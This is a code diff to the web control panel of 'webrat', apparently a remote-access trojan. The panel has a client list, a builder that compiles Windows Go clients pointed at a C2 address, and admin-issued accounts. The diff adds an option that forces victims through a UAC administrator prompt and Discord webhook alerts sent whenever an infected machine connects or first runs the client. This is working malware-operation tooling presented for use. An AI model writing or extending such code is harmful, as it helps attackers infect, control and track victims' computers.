@@ -25,6 +25,13 @@ td a{color:#e8e8e8;text-decoration:none}
 .pr-name{color:#e8e8e8;min-width:160px}
 .pr-path{color:#6f6f6f;overflow:hidden;text-overflow:ellipsis}
 .pr-row.own .pr-name{color:var(--acc)}
+.sw{display:flex;align-items:center;gap:9px;margin:7px 0;cursor:pointer;user-select:none;font-size:13px;color:#bbb}
+.sw input{position:absolute;opacity:0;pointer-events:none}
+.sw-i{position:relative;width:34px;height:18px;border-radius:9px;background:#1b1b1b;border:1px solid #272727;transition:.15s;flex:none}
+.sw-i::after{content:"";position:absolute;top:2px;left:2px;width:12px;height:12px;border-radius:50%;background:#777;transition:.15s}
+.sw input:checked+.sw-i{background:#1f1f1f;border-color:var(--acc)}
+.sw input:checked+.sw-i::after{left:17px;background:var(--acc)}
+.sw.off,.fld.off,#hook-tg.off{opacity:.4;pointer-events:none}
 `;
 
 const SNOW = `<script>
@@ -106,24 +113,23 @@ const head = (title, accent, snow) => `<!doctype html><html lang="ru"><head><met
 <link rel="stylesheet" href="/style.css">
 <style>:root{--acc:${/^#[0-9a-f]{6}$/i.test(accent || '') ? accent : '#8a8a8a'}}${extra}</style></head>`;
 
-function authPage(mode, error) {
-  const reg = mode === 'register';
-  return head(reg ? 'регистрация' : 'вход', '#8a8a8a', true) + `<body><div class="auth">
-<form class="card" method="post" action="/api/${reg ? 'register' : 'login'}">
+function authPage(error) {
+  return head('вход', '#8a8a8a', true) + `<body><div class="auth">
+<form class="card" method="post" action="/api/login">
   <div class="auth-logo">webrat</div>
-  <div class="auth-sub">${reg ? 'создание аккаунта' : 'вход в панель'}</div>
+  <div class="auth-sub">вход в панель</div>
   ${error ? `<div class="err">${esc(error)}</div>` : ''}
-  <label class="fld"><span>логин</span><input name="login" required minlength="3" maxlength="32" autocomplete="username"></label>
-  <label class="fld"><span>пароль</span><input name="password" type="password" required minlength="4" autocomplete="${reg ? 'new-password' : 'current-password'}"></label>
-  <button class="btn pri wide">${reg ? 'зарегистрироваться' : 'войти'}</button>
-  <div class="alt">${reg ? 'есть аккаунт — <a href="/login">войти</a>' : 'нет аккаунта — <a href="/register">создать</a>'}</div>
+  <label class="fld"><span>логин</span><input name="login" required minlength="3" maxlength="32" autocomplete="username" autofocus></label>
+  <label class="fld"><span>пароль</span><input name="password" type="password" required minlength="4" autocomplete="current-password"></label>
+  <button class="btn pri wide">войти</button>
+  <div class="alt">регистрации нет — аккаунты выдаёт админ</div>
 </form></div>${SNOW}</body></html>`;
 }
 
 function sidebar(user, active) {
   const item = (key, label, href) =>
     `<a class="nav-item${active === key ? ' active' : ''}" href="${href}">${label}</a>`;
-  return `<aside><div class="logo">webrat<span>panel v0.6</span></div><nav>
+  return `<aside><div class="logo">webrat<span>panel v0.7</span></div><nav>
 ${item('clients', 'клиенты', '/app')}
 ${item('builder', 'builder', '/app/builder')}
 ${item('settings', 'настройки', '/app/settings')}
@@ -193,7 +199,21 @@ function builderPage(user, host) {
     <label class="fld"><span>имя сборки</span><input id="name" type="text" value="build_001"></label>
     <label class="fld"><span>тег / группа</span><input id="tag" type="text" value="default"></label>
     <label class="fld"><span>c2 адрес</span><input id="c2" type="text" value="${esc(c2)}"></label>
-    <div class="out" style="margin-top:12px">go · windows/amd64 · один файл, зависимостей нет</div>
+
+    <h3 style="margin-top:20px">userinit</h3>
+    <label class="sw"><input type="checkbox" id="userinit"><span class="sw-i"></span><span class="sw-l">требовать права администратора</span></label>
+    <div class="out">клиент запросит UAC. если в окне нажать «нет» — вылезет ошибка с текстом про запуск от админа, процесс закроется</div>
+
+    <h3 style="margin-top:20px">discord webhook</h3>
+    <label class="sw"><input type="checkbox" id="hook"><span class="sw-i"></span><span class="sw-l">слать уведомления</span></label>
+    <label class="fld off" id="hook-fld"><span>ссылка вебхука</span><input id="webhook" type="text" placeholder="https://discord.com/api/webhooks/…" autocomplete="off" spellcheck="false"></label>
+    <div id="hook-tg" class="off">
+      <label class="sw"><input type="checkbox" id="conn" checked><span class="sw-i"></span><span class="sw-l">connect</span></label>
+      <label class="sw"><input type="checkbox" id="newconn" checked><span class="sw-i"></span><span class="sw-l">new connect</span></label>
+    </div>
+    <div class="out" style="margin-top:12px">connect — сообщение при каждом запуске, new connect — только при первом запуске на машине</div>
+
+    <div class="out" style="margin-top:16px">go · windows/amd64 · один файл, зависимостей нет</div>
   </div>
   <div class="card">
     <h3>результат</h3>
@@ -205,6 +225,18 @@ function builderPage(user, host) {
 const out = document.getElementById('out');
 const clean = (s) => String(s).replace(/[&<>"]/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[c]));
 
+const hook = document.getElementById('hook');
+const hookFld = document.getElementById('hook-fld');
+const hookTg = document.getElementById('hook-tg');
+
+function syncHook() {
+  const on = hook.checked;
+  hookFld.classList.toggle('off', !on);
+  hookTg.classList.toggle('off', !on);
+}
+hook.onchange = syncHook;
+syncHook();
+
 document.getElementById('go').onclick = async () => {
   out.innerHTML = 'статус: <b>компиляция…</b><br>это занимает до минуты';
   const r = await fetch('/api/build', {
@@ -213,7 +245,12 @@ document.getElementById('go').onclick = async () => {
     body: JSON.stringify({
       name: document.getElementById('name').value,
       tag: document.getElementById('tag').value,
-      c2: document.getElementById('c2').value
+      c2: document.getElementById('c2').value,
+      userinit: document.getElementById('userinit').checked,
+      hook: hook.checked,
+      webhook: document.getElementById('webhook').value,
+      conn: document.getElementById('conn').checked,
+      newconn: document.getElementById('newconn').checked
     })
   });
   const j = await r.json().catch(() => ({}));
